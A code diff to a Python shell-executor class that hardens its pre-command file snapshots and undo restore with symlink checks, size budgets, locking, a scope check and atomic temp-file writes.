     def _build_env(self, overrides: dict | None = None) -> dict:
         """Build execution environment with custom vars and overrides."""
@@ -1011,19 +1236,27 @@ class ShellExecutor:
     def _take_snapshot(self, command: str, paths: list[str]) -> StateSnapshot:
         """Take file state snapshot before destructive command."""
         files = {}
-        dirs_created = []
-
+        total_size = 0
         for path_str in paths:
             p = Path(path_str)
+            if not p.is_absolute():
+                p = Path(self._cwd) / p
+            p = p.absolute()
             try:
-                if p.is_file() and p.stat().st_size < self.MAX_SNAPSHOT_FILE:
-                    files[str(p.resolve())] = p.read_bytes()
-                elif p.is_dir():
-                    for child in p.rglob("*"):
-                        if child.is_file() and child.stat().st_size < self.MAX_SNAPSHOT_FILE:
-                            total_size = sum(len(v) for v in files.values())
-                            if total_size < 50 * 1024 * 1024:  # 50MB total cap
-                                files[str(child.resolve())] = child.read_bytes()
+                if self._has_link_component(p):
+                    continue
+                candidates = p.rglob('*') if p.is_dir() else [p]
+                for child in candidates:
+                    if str(child) in files or self._has_link_component(child) or not child.is_file():
+                        continue
+                    budget = min(self.MAX_SNAPSHOT_FILE, self.MAX_SNAPSHOT_TOTAL - total_size)
+                    if child.stat().st_size > budget:
+                        continue
+                    with child.open('rb') as stream:
+                        content = stream.read(budget + 1)
+                    if len(content) <= budget:
+                        files[str(child)] = content
+                        total_size += len(content)
             except (PermissionError, OSError):
                 pass
 
@@ -1032,34 +1265,66 @@ class ShellExecutor:
             command=command,
             timestamp=time.time(),
             files=files,
-            directories_created=dirs_created,
+            directories_created=[],
             cwd=self._cwd,
             description=f"Before: {command[:80]}",
         )
 
-        self._snapshots.append(snapshot)
-        while len(self._snapshots) > self._max_snapshots:
-            self._snapshots.pop(0)
+        with self._snapshot_lock:
+            self._snapshots.append(snapshot)
+            while len(self._snapshots) > self._max_snapshots:
+                self._snapshots.pop(0)
 
         return snapshot
 
     def undo_last(self) -> tuple[str, list[str]] | None:
         """Undo the last snapshotted command. Returns (command, restored_files)."""
-        if not self._snapshots:
-            return None
+        import tempfile
 
-        snapshot = self._snapshots.pop()
-        restored = []
+        from core.scope_client import require_scope
+        with self._snapshot_lock:
+            if not self._snapshots:
+                return None
+            require_scope('local_write', 'Restore files from an undo snapshot')
+            snapshot = self._snapshots[-1]
+            restored = []
+            pending = {}
+            for path_str, content in snapshot.files.items():
+                target = Path(path_str)
+                staged = None
+                try:
+                    if self._has_link_component(target):
+                        raise OSError('Undo target contains a link')
+                    target.parent.mkdir(parents=True, exist_ok=True)
+                    with tempfile.NamedTemporaryFile(prefix='.neuroshell-undo-', dir=target.parent, delete=False) as stream:
+                        staged = Path(stream.name)
+                        stream.write(content)
+                        stream.flush()
+                        os.fsync(stream.fileno())
+                    if target.exists():
+                        os.chmod(staged, target.stat().st_mode)
+                    if self._has_link_component(target):
+                        raise OSError('Undo target changed to a link')
+                    os.replace(staged, target)
+                    restored.append(path_str)
+                except OSError:
+                    pending[path_str] = content
+                finally:
+                    if staged is not None:
+                        try:
+                            staged.unlink(missing_ok=True)
+                        except OSError:
+                            pass
+            if pending:
+                snapshot.files = pending
+            else:
+                self._snapshots.pop()
+            return (snapshot.command, restored)
 
-        for path_str, content in snapshot.files.items():
-            try:
-                Path(path_str).parent.mkdir(parents=True, exist_ok=True)
-                Path(path_str).write_bytes(content)
-                restored.append(path_str)
-            except (PermissionError, OSError):
-                pass
-
-        return (snapshot.command, restored)
+    @staticmethod
+    def _has_link_component(path: Path) -> bool:
+        return any(part.is_symlink() or (hasattr(part, 'is_junction') and part.is_junction())
+                   for part in (path, *path.parents))
 
     def get_snapshots(self) -> list[dict]:
         """Get list of available undo snapshots with metadata."""
